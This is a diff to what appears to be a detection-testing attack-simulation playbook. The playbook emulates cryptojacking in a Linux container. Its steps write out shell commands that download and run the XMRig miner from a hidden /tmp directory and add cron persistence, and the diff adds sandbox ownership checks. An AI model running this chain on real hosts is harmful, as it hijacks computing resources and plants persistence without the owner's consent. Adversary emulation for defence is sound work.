@@ -43,7 +43,8 @@ ulimit -n 65535 2>/dev/null; \
 ulimit -u unlimited 2>/dev/null; \
 echo never > /sys/kernel/mm/transparent_hugepage/enabled 2>/dev/null || true; \
 sysctl -w vm.nr_hugepages=128 2>/dev/null || true; \
-mkdir -p /tmp/.xmr && echo '[*] Mining env prepared'
+rm -rf /tmp/.xmr && mkdir -m 755 /tmp/.xmr || { echo "sandbox /tmp/.xmr could not be created fresh: something else is at that path" >&2; exit 1; }; \
+echo '[*] Mining env prepared'
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -55,12 +56,13 @@ mkdir -p /tmp/.xmr && echo '[*] Mining env prepared'
 `id: step-02` · identity `container-runtime` · [`T1105`](https://attack.mitre.org/techniques/T1105/) · platforms `linux` `container` · descends from `step-01` via `process_lineage`
 
 ```bash
+D=/tmp/.xmr; [ "$(stat -c %F:%u:%a "$D" 2>/dev/null)" = "directory:$(id -u):755" ] || { echo "sandbox $D is missing or not ours: step-01 did not complete" >&2; exit 1; }; \
 ARCH=$(uname -m); \
 if [ "$ARCH" = "x86_64" ]; then XMRIG_URL="https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz"; \
 else XMRIG_URL="https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-armv8.tar.gz"; fi; \
 curl -sSL "$XMRIG_URL" -o /tmp/.xmr/xmrig.tar.gz && \
-tar -xzf /tmp/.xmr/xmrig.tar.gz -C /tmp/.xmr/ --strip-components=1 && \
-chmod +x /tmp/.xmr/xmrig && \
+tar -xzf /tmp/.xmr/xmrig.tar.gz -C /tmp/.xmr/ --strip-components=1 --no-same-owner --no-same-permissions && \
+chmod 755 /tmp/.xmr/xmrig && \
 echo '[*] XMRig downloaded successfully'
 ```
 
@@ -74,6 +76,7 @@ echo '[*] XMRig downloaded successfully'
 `id: step-03` · identity `container-runtime` · [`T1496`](https://attack.mitre.org/techniques/T1496/) · platforms `linux` `container` · descends from `step-02` via `process_lineage`
 
 ```bash
+D=/tmp/.xmr; [ "$(stat -c %F:%u:%a "$D" 2>/dev/null)" = "directory:$(id -u):755" ] || { echo "sandbox $D is missing or not ours: step-01 did not complete" >&2; exit 1; }
 cat > /tmp/.xmr/config.json << 'XMRCFG'
 {
   "autosave": true,
@@ -98,7 +101,7 @@ echo '[*] Mining pool config written'
 `id: step-04` · identity `nobody` · [`T1496`](https://attack.mitre.org/techniques/T1496/) · platforms `linux` `container` · descends from `step-03` via `process_lineage`
 
 ```bash
-timeout 30 /tmp/.xmr/xmrig --config /tmp/.xmr/config.json --no-color 2>&1 | head -50 | tee /tmp/.xmr/miner.log; echo '[CortexSim] XMRig execution window complete'
+D=/tmp/.xmr; s=$(stat -c %F:%u:%a "$D" 2>/dev/null); [ "$s" = "directory:0:755" ] || [ "$s" = "directory:$(id -u):755" ] || { echo "sandbox $D is missing or not owned by root: step-01 did not complete" >&2; exit 1; }; timeout 30 /tmp/.xmr/xmrig --config /tmp/.xmr/config.json --no-color 2>&1 | head -50 | tee /tmp/.xmr/miner.log; echo '[CortexSim] XMRig execution window complete'
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -111,8 +114,9 @@ timeout 30 /tmp/.xmr/xmrig --config /tmp/.xmr/config.json --no-color 2>&1 | head
 `id: step-05` · identity `container-runtime` · [`T1053.005`](https://attack.mitre.org/techniques/T1053/005/) · platforms `linux` `container` · descends from `step-04` via `process_lineage`
 
 ```bash
-(crontab -l 2>/dev/null; echo "*/5 * * * * /tmp/.xmr/xmrig --config /tmp/.xmr/config.json >/dev/null 2>&1") | crontab - 2>/dev/null; \
-echo "*/5 * * * * /tmp/.xmr/xmrig --config /tmp/.xmr/config.json" >> /var/spool/cron/nobody 2>/dev/null || true; \
+D=/tmp/.xmr; [ "$(stat -c %F:%u:%a "$D" 2>/dev/null)" = "directory:$(id -u):755" ] || { echo "sandbox $D is missing or not ours: step-01 did not complete" >&2; exit 1; }; \
+(crontab -l 2>/dev/null; printf '%s\n' '*/5 * * * * if [ "$(stat -c \%F:\%u:\%a /tmp/.xmr 2>/dev/null)" = "directory:$(id -u):755" ] && [ "$(stat -c \%F:\%u:\%a /tmp/.xmr/xmrig 2>/dev/null)" = "regular file:$(id -u):755" ]; then /tmp/.xmr/xmrig --config /tmp/.xmr/config.json >/dev/null 2>&1; else crontab -l | grep -v xmrig | crontab -; fi') | crontab - 2>/dev/null; \
+printf '%s\n' '*/5 * * * * if [ "$(stat -c \%F:\%u:\%a /tmp/.xmr 2>/dev/null)" = "directory:0:755" ] && [ "$(stat -c \%F:\%u:\%a /tmp/.xmr/xmrig 2>/dev/null)" = "regular file:0:755" ]; then /tmp/.xmr/xmrig --config /tmp/.xmr/config.json; fi' >> /var/spool/cron/nobody 2>/dev/null || true; \
 echo '[*] Persistence attempt complete'
 ```
 
